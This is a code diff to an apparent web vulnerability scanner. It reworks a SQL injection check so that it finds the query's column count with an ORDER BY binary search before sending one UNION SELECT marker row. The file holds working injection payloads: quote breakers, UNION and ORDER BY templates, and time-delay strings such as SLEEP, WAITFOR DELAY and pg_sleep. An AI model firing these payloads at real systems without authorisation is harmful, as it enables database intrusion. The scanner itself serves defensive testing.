@@ -13,9 +13,11 @@ FK-INJ004 proves it by a UNION: a random marker selected as a row of its own
 comes back in the answer. The control sends the same marker on its own and must
 not see it reflected, so an application that merely echoes the search term does
 not pass. A marker is counted only on a successful (2xx) answer, so an error page
-that repeats the request cannot stand in for the marker. The payloads are many, so they
-are sent only to an input where a lone quote changes the answer; an application that hides
-a broken query behind its usual empty answer is therefore not tested this way.
+that repeats the request cannot stand in for the marker. It runs only on an input
+where a lone quote changes the answer, and finds the query's column count with
+ORDER BY (a binary search) before sending a single marker UNION, rather than
+trying every breaker and count blind -- each wrong count is a database error, and
+on a route that usually works those errors make the scan's throttle back off.
 """
 
 from __future__ import annotations
@@ -42,20 +44,20 @@ PAIRS = tuple(
 )
 BREAKERS = allow(CLS, "'", '"', "')")
 QUOTES = BREAKERS[:2]
-# UNION proof: break out of the quoted (and possibly parenthesised) value, select a marker
-# row, and comment the rest. The marker sits in every column, so the column whose type the
-# database accepts carries it; the number of columns must match, so each count is tried.
+# UNION proof: break out of the quoted (and possibly parenthesised) value, select a marker row
+# in every column, and comment the rest. The column count must match the query's, so it is found
+# first with ORDER BY (valid up to the column count, an error past it) by a binary search, rather
+# than trying every count blind -- each wrong guess is a database error, and on a route that
+# usually works those errors make the scan's throttle back off, so fewer of them is much faster.
 _UNION_BREAKERS = ("'", "')", "'))", '"', '")', '"))')
-MAX_UNION_COLS = 12
-_UNION_COL = "'{m}'"
-UNIONS = allow(
-    CLS,
-    *[
-        f"{brk} UNION SELECT " + ",".join([_UNION_COL] * n) + "-- "
-        for brk in _UNION_BREAKERS
-        for n in range(1, MAX_UNION_COLS + 1)
-    ],
+MAX_UNION_COLS = (
+    20  # the largest column count the search looks for; real UNION injections are well under this
 )
+_ORDER_BY = {
+    brk: f"{brk} ORDER BY {{k}}-- " for brk in _UNION_BREAKERS
+}  # {{k}}, not {{n}}: fill() caps n as delay seconds
+_UNION_SELECT = {brk: f"{brk} UNION SELECT {{cols}}-- " for brk in _UNION_BREAKERS}
+allow(CLS, *_ORDER_BY.values(), *_UNION_SELECT.values())
 DELAYS = allow(
     CLS, "' OR SLEEP({n})-- ", "'; WAITFOR DELAY '0:0:{n}'-- ", "' OR pg_sleep({n}) IS NULL-- ",
     " OR SLEEP({n})", "'||(SELECT pg_sleep({n}))||'",
@@ -187,7 +189,7 @@ class _Union:
     env: Env
     marker: str = field(default_factory=lambda: "fkx" + secrets.token_hex(6))
     nothing: str = field(default_factory=lambda: f"zz{secrets.token_hex(3)}")
-    chosen: str | None = None
+    chosen: tuple[str, int] | None = None  # the breaker and column count that confirmed, once found
 
     async def _ask(self, label: str, value: str):
         resp, step, _ = await self.env.inj.send(label, self.cand.request(value))
@@ -218,16 +220,59 @@ class _Union:
                 return True
         return False
 
+    async def _order_ok(self, steps: list, brk: str, n: int) -> bool:
+        """Whether ``ORDER BY n`` through this breaker leaves a valid query (a real success)."""
+        resp, step = await self._ask("attack", self.nothing + fill(CLS, _ORDER_BY[brk], k=n))
+        steps.append(step)
+        return resp is not None and is_real_success(resp)
+
+    async def _columns(self, steps: list, brk: str) -> int | None:
+        """The query's column count through this breaker, or None if it does not break out cleanly.
+
+        ORDER BY is valid up to the column count and an error past it, so a binary search finds the
+        count in ~log2(MAX) requests. A breaker that stays inside the string literal keeps every
+        ORDER BY valid (no boundary) and is rejected; one that breaks the query invalidly fails at 1.
+        """
+        if not await self._order_ok(steps, brk, 1):
+            return None  # the breaker broke the query (wrong structure): nothing to count
+        if await self._order_ok(steps, brk, MAX_UNION_COLS + 1):
+            return None  # still valid past the ceiling: the payload never left the string literal
+        lo, hi = 1, MAX_UNION_COLS + 1  # ORDER BY lo is valid, ORDER BY hi is not
+        while hi - lo > 1:
+            mid = (lo + hi) // 2
+            if await self._order_ok(steps, brk, mid):
+                lo = mid
+            else:
+                hi = mid
+        return lo
+
+    async def _marker_returns(self, steps: list, brk: str, n: int) -> bool:
+        cols = ",".join([f"'{self.marker}'"] * n)
+        resp, step = await self._ask("attack", self.nothing + fill(CLS, _UNION_SELECT[brk], cols=cols))
+        steps.append(step)
+        return resp is not None and is_real_success(resp) and self.marker in (resp.text or "")
+
     async def attack(self) -> Run:
         steps: list = []
-        if not self.chosen and not await self._quote_matters(steps):
+        if self.chosen:
+            brk, n = self.chosen
+            ok = await self._marker_returns(steps, brk, n)
+            return Run(
+                steps,
+                verdict=Verdict(
+                    ok,
+                    "marker",
+                    "a UNION row carried the marker into the answer"
+                    if ok
+                    else "the cached UNION no longer returns the marker",
+                ),
+            )
+        if not await self._quote_matters(steps):
             return Run(steps, verdict=Verdict(False, "marker", "a quote did not change the answer"))
-        for template in [self.chosen] if self.chosen else UNIONS:
-            value = self.nothing + fill(CLS, template, m=self.marker)
-            resp, step = await self._ask("attack", value)
-            steps.append(step)
-            if resp is not None and is_real_success(resp) and self.marker in (resp.text or ""):
-                self.chosen = template
+        for brk in _UNION_BREAKERS:
+            n = await self._columns(steps, brk)
+            if n is not None and await self._marker_returns(steps, brk, n):
+                self.chosen = (brk, n)
                 return Run(
                     steps, verdict=Verdict(True, "marker", "a UNION row carried the marker into the answer")
                 )
